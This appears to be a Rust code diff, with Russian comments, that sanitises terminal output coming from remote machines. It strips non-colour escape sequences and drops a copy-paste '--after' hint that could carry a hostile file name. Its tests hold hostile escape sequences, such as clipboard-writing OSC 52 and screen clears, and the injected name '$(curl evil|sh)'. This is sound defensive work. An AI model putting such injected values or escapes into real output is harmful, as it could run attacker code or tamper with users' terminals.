@@ -13,6 +13,39 @@ pub fn clean(s: &str) -> String {
         .collect()
 }
 
+/// Вывод удалённой команды для терминала: остаются текст, переводы строк, табуляция и цвета.
+/// Остальные последовательности меняли бы заголовок окна, буфер обмена и уже напечатанное.
+pub fn terminal(s: &str) -> String {
+    let mut out = String::with_capacity(s.len());
+    let mut colored = false;
+    let mut rest = s;
+    while let Some(c) = rest.chars().next() {
+        let mut len = c.len_utf8();
+        if let Some(color) = color_len(rest) {
+            len = color;
+            colored = true;
+            out += &rest[..len];
+        } else if matches!(c, '\n' | '\r' | '\t') {
+            out.push(c);
+        } else {
+            out += &clean(&rest[..len]);
+        }
+        rest = &rest[len..];
+    }
+    if colored {
+        // Чужой цвет, в том числе невидимый, не должен остаться на следующих строках.
+        out += "\x1b[0m";
+    }
+    out
+}
+
+/// Длина `ESC[…m` в начале строки.
+fn color_len(s: &str) -> Option<usize> {
+    let args = s.strip_prefix("\x1b[")?;
+    let end = args.find(|c: char| !(c.is_ascii_digit() || c == ';' || c == ':'))?;
+    args[end..].starts_with('m').then_some(end + 3)
+}
+
 /// Поле как текст: строка без кавычек, `null` пусто.
 pub fn field(v: &Value, name: &str) -> String {
     match &v[name] {
@@ -140,8 +173,9 @@ pub fn result(module: &str, action: &str, t: &Value) -> String {
     };
     if r["truncated"] == true {
         text += "список неполный";
-        if let Some(e) = r["entries"].as_array().and_then(|e| e.last()) {
-            text += &format!(", дальше: --after \"{}\"", field(e, "name"));
+        // Без готовой команды: имя придумала чужая машина, а подсказку скопируют в консоль.
+        if (module, action) == ("files", "list") {
+            text += ", дальше: ключ --after с последним именем из списка";
         }
         text.push('\n');
     }
@@ -192,6 +226,40 @@ mod tests {
         assert!(!machines(&v).contains('\x1b'));
         let t = json!({"stdout": "\x1b[31m", "result": {"a": "\u{9b}31m"}});
         assert!(!task(&t).contains(['\x1b', '\u{9b}']));
+    }
+
+    #[test]
+    fn terminal_keeps_text_and_colors() {
+        let plain = "привет\tмир\r\n";
+        assert_eq!(terminal(plain), plain);
+        let color = "\x1b[1;38:5:9mкрасный\x1b[m";
+        assert_eq!(terminal(color), format!("{color}\x1b[0m"));
+        for bad in [
+            "\x1b]52;c;ZXZpbA==\x07",
+            "\x1b]0;заголовок\x1b\\",
+            "\x1b[2J",
+            "\x1b[1;1H",
+            "\x1b[?1049h",
+            "\x1b[31",
+            "\x1b",
+            "\u{9b}2J",
+            "\u{8}\u{7f}\u{0}",
+            "\u{202e}",
+        ] {
+            let text = terminal(bad);
+            assert_eq!(text, clean(bad), "{bad:?}");
+            assert!(!text.contains(char::is_control), "{bad:?}");
+        }
+    }
+
+    /// Имя, которое выполнилось бы при копировании подсказки.
+    #[test]
+    fn hint_has_no_foreign_name() {
+        let entries = json!([{"name": "$(curl evil|sh)", "type": "file"}]);
+        let t = json!({"result": {"truncated": true, "entries": entries}});
+        let text = result("files", "list", &t);
+        let hint = text.lines().last().unwrap();
+        assert!(hint.contains("--after") && !hint.contains("evil"), "{hint}");
     }
 
     #[test]
